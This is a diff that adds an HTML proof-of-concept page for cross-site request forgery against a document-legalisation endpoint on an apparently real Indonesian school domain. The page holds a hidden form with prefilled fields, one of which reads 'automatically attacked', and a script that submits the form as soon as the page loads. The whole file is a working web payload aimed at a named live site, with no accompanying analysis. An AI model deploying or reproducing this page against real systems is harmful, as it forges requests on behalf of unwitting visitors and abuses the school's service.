@@ -1,0 +1,18 @@
+<html>
+<body>
+    <form id="csrfForm" action="https://legalisir.smkn1pbg.sch.id/Legalisir/tambah" method="POST" enctype="multipart/form-data">
+        <input name="nama" value="Auto CSRF">
+        <input name="thn" value="2023">
+        <input name="jenis_legalisir" value="Ijazah">
+        <input name="keperluan" value="Diserang otomatis">
+        <input name="kegiatan" value="Kuliah">
+        <input name="no_wa" value="123456789">
+    </form>
+
+    <script>
+        window.onload = function() {
+            document.getElementById("csrfForm").submit();
+        }
+    </script>
+</body>
+</html>
